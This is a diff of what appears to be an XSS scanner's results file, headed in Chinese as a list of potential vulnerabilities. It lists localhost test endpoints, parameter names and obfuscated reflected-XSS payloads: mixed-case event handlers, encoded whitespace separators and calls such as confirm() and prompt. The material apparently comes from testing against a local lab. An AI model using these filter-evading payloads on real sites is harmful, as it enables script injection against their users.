@@ -1,32 +1,3 @@
 潜在漏洞列表 (URL | 参数 | Payload)
 ============================================================
-http://localhost:7000/xss/reflect/js3 | in | <DETaILs%0doNToGgle%0d=%0dconfirm()%0dx>
-http://localhost:7000/xss/reflect/full1 | in | <a%0aoNMOUSeoveR+=+(prompt)``%0dx>v3dm0s
-http://localhost:7000/xss/reflect/textarea2 | in | <A/+/oNMoUseoveR%09=%09confirm()%0dx>v3dm0s
-http://localhost:7000/xss/reflect/enc2 | in | \";(confirm)()//
-http://localhost:7000/xss/reflect/js3_notags_fp | in | <html%09OnmOuSeoVeR+=+(prompt)``//
-http://localhost:7000/xss/reflect/textarea2_fp | in | <hTML/+/OnpOinTerENTer%0a=%0aa=prompt,a()%0dx>
-http://localhost:7000/xss/reflect/textarea1 | in | <DEtaIlS%0aontogGLE%0a=%0a[8].find(confirm)>
-http://localhost:7000/xss/reflect/js6_sq | in | <DEtAiLS/+/ONtogGLE%0d=%0da=prompt,a()//
-http://localhost:7000/xss/reflect/js_script_close | in | <DeTAils%0donPOiNtEreNtER%09=%09confirm()//
-http://localhost:7000/xss/reflect/oneclick1 | in | \"/+/AUtofocUS/+/OnfOcUS=a=prompt,a()/+/\"
-http://localhost:7000/xss/reflect/js3_notags | in | <d3v/+/ONmOuseOVER%09=%09(confirm)()%0dx>v3dm0s
-http://localhost:7000/xss/reflect/raw1 | in | <dETAiLS%0aonpOiNteREntEr+=+[8].find(confirm)//
-http://localhost:7000/xss/reflect/doubq1 | in | <htML%0doNMoUSeOVer+=+(confirm)()//
-http://localhost:7000/xss/reflect/js6_sq_combo1 | in | \"%0aaUtOfocuS%0aonfOcUs=(confirm)()%0a\"
-http://localhost:7000/xss/reflect/textarea1_fp | in | <d3v/+/OnmouSEOvER%0a=%0a(prompt)``>v3dm0s
-http://localhost:7000/xss/reflect/raw1_fp | in | };(prompt)``//\
-http://localhost:7000/xss/reflect/onmouseover_unquoted_fp | in | ><D3v%0aONPOINTerENTer%09=%09[8].find(confirm)%0dx>v3dm0s
-http://localhost:7000/xss/reflect/js3_fp | in | <htML/+/OnmoUseOVer%0a=%0a(confirm)()%0dx>
-http://localhost:7000/xss/reflect/js4_dq_fp | in | <HtML/+/onpoINTERentER%0a=%0aconfirm()//
-http://localhost:7000/xss/reflect/js4_dq | in | <d3v%09OnmOUSEOVeR%0a=%0aconfirm()>v3dm0s
-http://localhost:7000/xss/reflect/onmouseover_unquoted | in | ><D3v%0dOnpOINteRenTEr%0d=%0d(prompt)``>v3dm0s
-http://localhost:7000/xss/reflect/rs1 | in | <html%0aONPoINTeREnTEr%0d=%0d(prompt)``//
-http://localhost:7000/xss/reflect/onmouseover | in | "><D3V%0aonMOuseoVeR+=+[8].find(confirm)%0dx>v3dm0s
-http://localhost:7000/xss/reflect/backslash1 | in | <a%0aOnpOInTErentER+=+a=prompt,a()//v3dm0s
-http://localhost:7000/xss/reflect/onmouseover_div_unquoted | in | ><a%09onPointErEnTER%0a=%0aconfirm()>v3dm0s
-http://localhost:7000/xss/reflect/basic_in_tag | in | <D3v/+/OnmOUseoVEr%0d=%0d(prompt)``%0dx>v3dm0s
-http://localhost:7000/xss/reflect/onmouseover_div_unquoted_fp | in | ><d3v%0aONmouSeoVER%0a=%0a(prompt)``>v3dm0s
-http://localhost:7000/xss/reflect/js3_search_fp | in | </TItLe><DETAIls%0aONpOIntErENter%0d=%0dconfirm()%0dx//
-http://localhost:7000/xss/reflect/enc2_fp | in | \";(confirm)()//
-http://localhost:7000/xss/reflect/js6_sq_fp | in | \"%0dAuTOFocUS%0donFOcUS=confirm()%0d\"
+http://localhost:8888/xss/reflect | q | <htMl%09ONmouseoVer+=+confirm()//
